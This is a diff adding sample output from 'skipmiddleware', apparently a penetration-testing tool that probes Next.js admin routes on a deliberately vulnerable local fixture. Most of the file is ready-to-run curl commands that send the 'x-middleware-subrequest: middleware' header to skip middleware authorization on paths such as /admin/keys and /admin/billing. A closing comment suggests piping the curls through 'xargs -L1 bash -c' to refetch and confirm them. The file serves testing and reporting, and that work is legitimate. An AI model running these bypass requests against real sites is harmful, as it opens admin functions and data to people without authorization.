@@ -1,0 +1,25 @@
+# Probe a list of candidate Next.js admin paths against a deliberately-vulnerable
+# fixture (examples/fixtures/vulnerable_next.py). Progress bar streams on stderr,
+# the actionable curls land on stdout so you can pipe them into another tool.
+$ ./skipmiddleware --file urls.txt --threads 4
+
+# stderr — animated progress bar (snapshots at 16% / 41% / 70% / 100%):
+[████····················]  16% (2/10)
+[██████████··············]  41% (4/10)
+[█████████████████·······]  70% (7/10)
+[████████████████████████] 100% (10/10)
+
+# stdout — actionable bypass curls:
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin"
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin/users"
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin/billing"
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin/settings"
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin/keys"
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin/audit"
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin/reports"
+curl -i -H 'x-middleware-subrequest: middleware' "http://127.0.0.1:8765/admin/exports"
+
+# probed=10 confirmed=8 skipped=2
+
+# Pipe each curl into a clipboard, or wrap with `xargs -L1 bash -c` to refetch
+# and confirm the 200 before pasting into the report.
